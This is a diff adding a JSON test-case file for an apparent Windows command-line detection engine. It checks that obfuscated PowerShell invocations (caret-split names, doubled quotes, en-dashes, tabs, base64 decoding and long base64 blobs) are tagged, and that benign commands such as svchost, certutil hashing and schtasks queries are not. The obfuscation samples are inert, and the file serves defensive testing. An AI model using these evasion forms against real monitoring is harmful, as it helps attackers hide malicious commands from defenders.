+   "cmd": "p^o^w^e^r^s^h^e^l^l -c \"[Convert]::FromBase64String($x)\"",
+   "expect": [
+    "b64",
+    "caret"
+   ],
+   "label": "base64 decode [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL -C WRITE-OUTPUT QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB",
+   "expect": [
+    "longb64"
+   ],
+   "label": "long base64 blob (no -enc) [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \u2013c Write-Output QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB",
+   "expect": [
+    "longb64"
+   ],
+   "label": "long base64 blob (no -enc) [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \t-c \tWrite-Output \tQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB",
+   "expect": [
+    "longb64"
+   ],
+   "label": "long base64 blob (no -enc) [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell -c Write-Output QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB",
+   "expect": [
+    "longb64"
+   ],
+   "label": "long base64 blob (no -enc) [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l -c Write-Output QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB",
+   "expect": [
+    "caret",
+    "longb64"
+   ],
+   "label": "long base64 blob (no -enc) [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "C:\\WINDOWS\\SYSTEM32\\SVCHOST.EXE -K NETSVCS -P",
+   "expect": [],
+   "label": "none: svchost group [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\Windows\\system32\\svchost.exe \u2013k netsvcs \u2013p",
+   "expect": [],
+   "label": "none: svchost group [dash]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\Windows\\system32\\svchost.exe \t-k \tnetsvcs \t-p",
+   "expect": [],
+   "label": "none: svchost group [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\W\"\"indows\\system32\\svchost.exe -k netsvcs -p",
+   "expect": [],
+   "label": "none: svchost group [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\W^i^n^d^o^w^s\\s^y^s^t^e^m32\\s^v^c^h^o^s^t.e^x^e -k netsvcs -p",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: svchost group [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\PROGRAM FILES\\GOOGLE\\CHROME\\APPLICATION\\CHROME.EXE\" --TYPE=RENDERER",
+   "expect": [],
+   "label": "none: browser [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\Program \tFiles\\Google\\Chrome\\Application\\chrome.exe\" \t--type=renderer",
+   "expect": [],
+   "label": "none: browser [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\P\"\"rogram Files\\Google\\Chrome\\Application\\chrome.exe\" --type=renderer",
+   "expect": [],
+   "label": "none: browser [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\P^r^o^g^r^a^m F^i^l^e^s\\G^o^o^g^l^e\\C^h^r^o^m^e\\A^p^p^l^i^c^a^t^i^o^n\\c^h^r^o^m^e.e^x^e\" --type=renderer",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: browser [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "POWERSHELL.EXE -EXECUTIONPOLICY REMOTESIGNED -FILE C:\\SCRIPTS\\BACKUP.PS1",
+   "expect": [],
+   "label": "none: signed-policy admin script [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "powershell.exe \u2013ExecutionPolicy RemoteSigned \u2013File C:\\Scripts\\backup.ps1",
+   "expect": [],
+   "label": "none: signed-policy admin script [dash]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "powershell.exe \t-ExecutionPolicy \tRemoteSigned \t-File \tC:\\Scripts\\backup.ps1",
+   "expect": [],
+   "label": "none: signed-policy admin script [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "p\"\"owershell.exe -ExecutionPolicy RemoteSigned -File C:\\Scripts\\backup.ps1",
+   "expect": [],
+   "label": "none: signed-policy admin script [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l.e^x^e -ExecutionPolicy RemoteSigned -File C:\\Scripts\\backup.ps1",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: signed-policy admin script [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "PING -W 1 8.8.8.8",
+   "expect": [],
+   "label": "none: ping timeout looks like -w 1 (no PowerShell context) [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "ping \u2013w 1 8.8.8.8",
+   "expect": [],
+   "label": "none: ping timeout looks like -w 1 (no PowerShell context) [dash]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "ping \t-w \t1 \t8.8.8.8",
+   "expect": [],
+   "label": "none: ping timeout looks like -w 1 (no PowerShell context) [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "p\"\"ing -w 1 8.8.8.8",
+   "expect": [],
+   "label": "none: ping timeout looks like -w 1 (no PowerShell context) [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "p^i^n^g -w 1 8.8.8.8",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: ping timeout looks like -w 1 (no PowerShell context) [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "FINDSTR -E FOOBARFOOBARFOOBARFOOBAR FILE.TXT",
+   "expect": [],
+   "label": "none: -e outside PowerShell context [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "findstr \u2013e foobarfoobarfoobarfoobar file.txt",
+   "expect": [],
+   "label": "none: -e outside PowerShell context [dash]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "findstr \t-e \tfoobarfoobarfoobarfoobar \tfile.txt",
+   "expect": [],
+   "label": "none: -e outside PowerShell context [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "f\"\"indstr -e foobarfoobarfoobarfoobar file.txt",
+   "expect": [],
+   "label": "none: -e outside PowerShell context [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "f^i^n^d^s^t^r -e foobarfoobarfoobarfoobar file.txt",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: -e outside PowerShell context [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "POWERSHELL.EXE -ENCODING UTF8 -COMMAND GET-DATE",
+   "expect": [],
+   "label": "none: -Encoding is not -EncodedCommand [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "powershell.exe \u2013Encoding utf8 \u2013Command Get-Date",
+   "expect": [],
+   "label": "none: -Encoding is not -EncodedCommand [dash]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "powershell.exe \t-Encoding \tutf8 \t-Command \tGet-Date",
+   "expect": [],
+   "label": "none: -Encoding is not -EncodedCommand [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "p\"\"owershell.exe -Encoding utf8 -Command Get-Date",
+   "expect": [],
+   "label": "none: -Encoding is not -EncodedCommand [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l.e^x^e -Encoding utf8 -Command Get-Date",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: -Encoding is not -EncodedCommand [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\WINDOWS\\SYSTEM32\\RUNDLL32.EXE C:\\WINDOWS\\SYSTEM32\\SHELL32.DLL,CONTROL_RUNDLL",
+   "expect": [],
+   "label": "none: control panel [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\Windows\\System32\\rundll32.exe \tC:\\Windows\\System32\\shell32.dll,Control_RunDLL",
+   "expect": [],
+   "label": "none: control panel [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\W\"\"indows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,Control_RunDLL",
+   "expect": [],
+   "label": "none: control panel [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\W^i^n^d^o^w^s\\S^y^s^t^e^m32\\r^u^n^d^l^l32.e^x^e C:\\Windows\\System32\\shell32.dll,Control_RunDLL",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: control panel [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "%WINDIR%\\SYSTEM32\\RUNDLL32.EXE /D ACPROXY.DLL,PERFORMAUTOCHKOPERATIONS",
+   "expect": [],
+   "label": "none: built-in task action [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "%windir%\\system32\\rundll32.exe \t/d \tacproxy.dll,PerformAutochkOperations",
+   "expect": [],
+   "label": "none: built-in task action [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "%w\"\"indir%\\system32\\rundll32.exe /d acproxy.dll,PerformAutochkOperations",
+   "expect": [],
+   "label": "none: built-in task action [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "%w^i^n^d^i^r%\\s^y^s^t^e^m32\\r^u^n^d^l^l32.e^x^e /d acproxy.dll,PerformAutochkOperations",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: built-in task action [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\PROGRAM FILES\\MICROSOFT OFFICE\\ROOT\\OFFICE16\\WINWORD.EXE\" /N \"C:\\USERS\\BOB\\DOCUMENTS\\DOC.DOCX\"",
+   "expect": [],
+   "label": "none: Word opening a document [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\Program \tFiles\\Microsoft \tOffice\\root\\Office16\\WINWORD.EXE\" \t/n \t\"C:\\Users\\bob\\Documents\\doc.docx\"",
+   "expect": [],
+   "label": "none: Word opening a document [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\P\"\"rogram Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" /n \"C:\\Users\\bob\\Documents\\doc.docx\"",
+   "expect": [],
+   "label": "none: Word opening a document [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\P^r^o^g^r^a^m F^i^l^e^s\\M^i^c^r^o^s^o^f^t O^f^f^i^c^e\\r^o^o^t\\O^f^f^i^c^e16\\W^I^N^W^O^R^D.E^X^E\" /n \"C:\\Users\\bob\\Documents\\doc.docx\"",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: Word opening a document [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\WINDOWS\\SYSTEM32\\WINDOWSPOWERSHELL\\V1.0\\POWERSHELL.EXE -NOPROFILE -NONINTERACTIVE -COMMAND GET-SERVICE",
+   "expect": [],
+   "label": "none: benign PowerShell [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe \u2013NoProfile \u2013NonInteractive \u2013Command Get-Service",
+   "expect": [],
+   "label": "none: benign PowerShell [dash]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe \t-NoProfile \t-NonInteractive \t-Command \tGet-Service",
+   "expect": [],
+   "label": "none: benign PowerShell [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\W\"\"indows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -NonInteractive -Command Get-Service",
+   "expect": [],
+   "label": "none: benign PowerShell [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\W^i^n^d^o^w^s\\S^y^s^t^e^m32\\W^i^n^d^o^w^s^P^o^w^e^r^S^h^e^l^l\\v1.0\\p^o^w^e^r^s^h^e^l^l.e^x^e -NoProfile -NonInteractive -Command Get-Service",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: benign PowerShell [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "MSIEXEC.EXE /I C:\\INSTALLERS\\APP.MSI /QN",
+   "expect": [],
+   "label": "none: local MSI [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "msiexec.exe \t/i \tC:\\Installers\\app.msi \t/qn",
+   "expect": [],
+   "label": "none: local MSI [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "m\"\"siexec.exe /i C:\\Installers\\app.msi /qn",
+   "expect": [],
+   "label": "none: local MSI [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "m^s^i^e^x^e^c.e^x^e /i C:\\Installers\\app.msi /qn",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: local MSI [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\PROGRAM FILES\\GIT\\USR\\BIN\\SSH.EXE\" -L 8080:LOCALHOST:80 HOST",
+   "expect": [],
+   "label": "none: local port forward [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\Program Files\\Git\\usr\\bin\\ssh.exe\" \u2013L 8080:localhost:80 host",
+   "expect": [],
+   "label": "none: local port forward [dash]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\Program \tFiles\\Git\\usr\\bin\\ssh.exe\" \t-L \t8080:localhost:80 \thost",
+   "expect": [],
+   "label": "none: local port forward [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\P\"\"rogram Files\\Git\\usr\\bin\\ssh.exe\" -L 8080:localhost:80 host",
+   "expect": [],
+   "label": "none: local port forward [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\P^r^o^g^r^a^m F^i^l^e^s\\G^i^t\\u^s^r\\b^i^n\\s^s^h.e^x^e\" -L 8080:localhost:80 host",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: local port forward [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "CERTUTIL -HASHFILE FILE.EXE SHA256",
+   "expect": [],
+   "label": "none: certutil hashing [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "certutil \u2013hashfile file.exe SHA256",
+   "expect": [],
+   "label": "none: certutil hashing [dash]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "certutil \t-hashfile \tfile.exe \tSHA256",
+   "expect": [],
+   "label": "none: certutil hashing [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "c\"\"ertutil -hashfile file.exe SHA256",
+   "expect": [],
+   "label": "none: certutil hashing [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "c^e^r^t^u^t^i^l -hashfile file.exe SHA256",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: certutil hashing [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "CMD /C \"DIR ^| FINDSTR X\"",
+   "expect": [],
+   "label": "none: single caret escape [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "cmd \t/c \t\"dir \t^| \tfindstr \tx\"",
+   "expect": [],
+   "label": "none: single caret escape [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "c\"\"md /c \"dir ^| findstr x\"",
+   "expect": [],
+   "label": "none: single caret escape [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\USERS\\BOB\\APPDATA\\LOCAL\\MICROSOFT\\TEAMS\\UPDATE.EXE\" --PROCESSSTART TEAMS.EXE",
+   "expect": [],
+   "label": "none: per-user app updater [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\Users\\bob\\AppData\\Local\\Microsoft\\Teams\\Update.exe\" \t--processStart \tTeams.exe",
+   "expect": [],
+   "label": "none: per-user app updater [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\U\"\"sers\\bob\\AppData\\Local\\Microsoft\\Teams\\Update.exe\" --processStart Teams.exe",
+   "expect": [],
+   "label": "none: per-user app updater [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\U^s^e^r^s\\b^o^b\\A^p^p^D^a^t^a\\L^o^c^a^l\\M^i^c^r^o^s^o^f^t\\T^e^a^m^s\\U^p^d^a^t^e.e^x^e\" --processStart Teams.exe",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: per-user app updater [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "SCHTASKS /QUERY /FO CSV",
+   "expect": [],
+   "label": "none: task query [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "schtasks \t/query \t/fo \tcsv",
+   "expect": [],
+   "label": "none: task query [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "s\"\"chtasks /query /fo csv",
+   "expect": [],
+   "label": "none: task query [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "s^c^h^t^a^s^k^s /query /fo csv",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: task query [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "POWERSHELL -W NORMAL -C GET-DATE",
+   "expect": [],
+   "label": "none: normal window [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "powershell \u2013w normal \u2013c Get-Date",
+   "expect": [],
+   "label": "none: normal window [dash]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "powershell \t-w \tnormal \t-c \tGet-Date",
+   "expect": [],
+   "label": "none: normal window [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "p\"\"owershell -w normal -c Get-Date",
+   "expect": [],
+   "label": "none: normal window [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l -w normal -c Get-Date",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: normal window [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\WINDOWS\\SYSTEM32\\CONHOST.EXE 0XFFFFFFFF -FORCEV1",
+   "expect": [],
+   "label": "none: conhost default [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\Windows\\system32\\conhost.exe 0xffffffff \u2013ForceV1",
+   "expect": [],
+   "label": "none: conhost default [dash]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\Windows\\system32\\conhost.exe \t0xffffffff \t-ForceV1",
+   "expect": [],
+   "label": "none: conhost default [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\W\"\"indows\\system32\\conhost.exe 0xffffffff -ForceV1",
+   "expect": [],
+   "label": "none: conhost default [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "C:\\W^i^n^d^o^w^s\\s^y^s^t^e^m32\\c^o^n^h^o^s^t.e^x^e 0xffffffff -ForceV1",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: conhost default [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\PROGRAM FILES\\TAILSCALE\\TAILSCALED.EXE\"",
+   "expect": [],
+   "label": "none: tunnel products are flagged by the RMM list, not arg rules [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\Program \tFiles\\Tailscale\\tailscaled.exe\"",
+   "expect": [],
+   "label": "none: tunnel products are flagged by the RMM list, not arg rules [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\P\"\"rogram Files\\Tailscale\\tailscaled.exe\"",
+   "expect": [],
+   "label": "none: tunnel products are flagged by the RMM list, not arg rules [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\P^r^o^g^r^a^m F^i^l^e^s\\T^a^i^l^s^c^a^l^e\\t^a^i^l^s^c^a^l^e^d.e^x^e\"",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: tunnel products are flagged by the RMM list, not arg rules [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\PROGRAM FILES\\APP\\APP.EXE\" --URL HTTPS://INTRANET.LOCAL/APP",
+   "expect": [],
+   "label": "none: hostname URL [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\Program \tFiles\\App\\app.exe\" \t--url \thttps://intranet.local/app",
+   "expect": [],
+   "label": "none: hostname URL [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\P\"\"rogram Files\\App\\app.exe\" --url https://intranet.local/app",
+   "expect": [],
+   "label": "none: hostname URL [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "\"C:\\P^r^o^g^r^a^m F^i^l^e^s\\A^p^p\\a^p^p.e^x^e\" --url https://intranet.local/app",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: hostname URL [carets]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "FIRMWARE-UPDATE.EXE --IEXPRESS",
+   "expect": [],
+   "label": "none: iex substring inside a word [upper]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "firmware-update.exe \t--iexpress",
+   "expect": [],
+   "label": "none: iex substring inside a word [spaces]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "f\"\"irmware-update.exe --iexpress",
+   "expect": [],
+   "label": "none: iex substring inside a word [quotes]",
+   "mode": "exact"
+  },
+  {
+   "cmd": "f^i^r^m^w^a^r^e-u^p^d^a^t^e.e^x^e --iexpress",
+   "expect": [
+    "caret"
+   ],
+   "label": "none: iex substring inside a word [carets]",
+   "mode": "exact"
+  }
+ ]
+}
